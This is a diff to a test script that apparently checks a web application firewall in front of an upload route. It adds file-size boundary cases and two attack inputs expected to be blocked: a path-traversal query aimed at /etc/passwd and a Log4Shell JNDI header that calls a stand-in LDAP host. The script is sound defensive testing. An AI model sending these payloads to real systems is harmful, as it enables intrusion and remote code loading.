@@ -56,6 +56,7 @@ try {
   for (const [name, size] of [
     ['small.pdf', 64],
     ['20m.pdf', 20 * 1024 * 1024],
+    ['20m-plus-one.pdf', 20 * 1024 * 1024 + 1],
     ['23m.pdf', 23 * 1024 * 1024],
   ]) {
     const bytes = Buffer.alloc(size, 32);
@@ -177,6 +178,35 @@ try {
       ],
     ],
     [
+      // 20 MiB exactly is the documented per-file maximum. It must traverse
+      // the edge in full, not be exempted from inspection and not be blocked by
+      // a false positive.
+      'multipart-20m-exact-file-limit',
+      200,
+      [
+        '-H',
+        'Expect:',
+        '-F',
+        `file=@${directory}/20m.pdf;type=application/pdf`,
+      ],
+    ],
+    [
+      // One byte over the documented 20 MiB *file* bound, but still inside the
+      // 21 MiB whole-request envelope. The edge must carry it: enforcing a
+      // 20 MiB WAF ceiling here would refuse legitimate boundary traffic, and
+      // the per-file refusal belongs to the application parser (#13), which
+      // `pnpm check:edge` proves against the real route. The spike responder has
+      // no parser, so 200 is the correct edge-level answer.
+      'multipart-20m-plus-one-byte-inside-envelope',
+      200,
+      [
+        '-H',
+        'Expect:',
+        '-F',
+        `file=@${directory}/20m-plus-one.pdf;type=application/pdf`,
+      ],
+    ],
+    [
       'multipart-over-limit',
       413,
       [
@@ -205,6 +235,16 @@ try {
         '-F',
         `file=@${directory}/small.pdf;type=application/pdf`,
       ],
+    ],
+    [
+      'path-traversal-encoded-query',
+      403,
+      ['--get', '--data-urlencode', 'file=../../../../etc/passwd'],
+    ],
+    [
+      'log4shell-header',
+      403,
+      ['-H', 'X-Api-Version: ${jndi:ldap://203.0.113.9/a}'],
     ],
   ];
   for (const [name, expected, args] of cases) {
@@ -262,6 +302,7 @@ try {
           'Synthetic upstream only; no TLS or application integration proof.',
           'Expect: 100-continue remains rejected by CRS; no rule bypass added.',
           'Synthetic PDF payloads are not a parser/scanner acceptance test.',
+          'The integrated application path, trusted-proxy spoofing, CSP/HSTS and upload envelope are proved separately by `pnpm check:edge` (scripts/edge-checks.mjs).',
         ],
       },
       null,
